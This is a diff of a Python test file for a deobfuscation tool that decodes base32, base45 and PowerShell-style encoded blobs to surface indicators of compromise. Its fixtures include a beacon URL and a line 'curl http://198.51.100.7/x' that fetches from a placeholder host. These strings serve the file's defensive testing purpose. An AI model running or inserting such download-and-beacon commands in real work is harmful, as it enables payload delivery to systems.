@@ -9,9 +9,23 @@ recovers the hidden IoC and the decode recipe, safely, with no third-party depen
 import base64
 import gzip
 
-import pytest
-
 from src.clients.common.deobfuscate import deobfuscate
+
+_B45_ALPHABET = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZ $%*+-./:"
+
+
+def _encode_base45(data: bytes) -> str:
+    """RFC 9285 base45 encoder (test-only, to build inputs for the decoder)."""
+    out = []
+    for i in range(0, len(data), 2):
+        pair = data[i : i + 2]
+        if len(pair) == 2:
+            n = pair[0] * 256 + pair[1]
+            out += [_B45_ALPHABET[n % 45], _B45_ALPHABET[(n // 45) % 45], _B45_ALPHABET[n // 2025]]
+        else:
+            n = pair[0]
+            out += [_B45_ALPHABET[n % 45], _B45_ALPHABET[n // 45]]
+    return "".join(out)
 
 # The exact cradle recovered from the live range (regression anchor). We encode it the way
 # PowerShell does (base64 of UTF-16LE) rather than pasting a copied blob, so the test is exact.
@@ -165,22 +179,42 @@ def test_random_alnum_token_still_not_decoded():
     assert not r.decoded
 
 
-def test_chepy_optional_absent_is_graceful(monkeypatch):
-    # with chepy unavailable, use_chepy=True must still work via the DIY core only
-    import src.clients.common.deobfuscate as d
-
-    monkeypatch.setattr(d, "_load_chepy", lambda: None, raising=False)
-    r = d.deobfuscate(_ps_encoded("hostname"), use_chepy=True)
-    assert r.decoded  # DIY core still cracks it
-    assert not any(step.startswith("chepy:") for step in r.recipe)
-
-
-def test_chepy_long_tail_base32_when_installed():
-    # the optional long-tail path: chepy cracks a base32 blob the stdlib core doesn't handle.
-    pytest.importorskip("chepy")
+def test_long_tail_base32_stdlib():
+    # the long-tail path (stdlib, no third-party dep): a base32 blob the base64/hex core misses.
     inner = "http://203.0.113.9/beacon"
     b32 = base64.b32encode(inner.encode()).decode()
     r = deobfuscate(b32)
     assert r.decoded
     assert inner in r.combined_text
-    assert any(step.startswith("chepy:") for step in r.recipe)
+    assert "base32" in r.recipe
+
+
+def test_long_tail_base45_stdlib():
+    # RFC 9285 base45 (e.g. EU Digital COVID certs) — decoded by the stdlib long-tail pass.
+    from src.clients.common.deobfuscate import _decode_base45
+
+    inner = "curl http://198.51.100.7/x"
+    b45 = _encode_base45(inner.encode())
+    assert _decode_base45(b45) == inner.encode()  # sanity: our decoder round-trips
+    r = deobfuscate(b45)
+    assert r.decoded
+    assert inner in r.combined_text
+    assert "base45" in r.recipe
+
+
+def test_long_tail_disabled_is_respected():
+    # use_long_tail=False must skip the base32/45/36 pass entirely
+    b32 = base64.b32encode(b"http://203.0.113.9/beacon").decode()
+    r = deobfuscate(b32, use_long_tail=False)
+    assert not r.decoded
+
+
+def test_no_chepy_import_no_third_party_dependency():
+    # regression: the long-tail path must NOT import chepy/pgpy (pgpy is unimportable on 3.13
+    # and poisoned sys.modules, crashing unrelated Elasticsearch client construction).
+    import sys
+
+    sys.modules.pop("chepy", None)
+    deobfuscate(base64.b32encode(b"http://203.0.113.9/beacon").decode())
+    assert "chepy" not in sys.modules
+    assert "pgpy" not in sys.modules
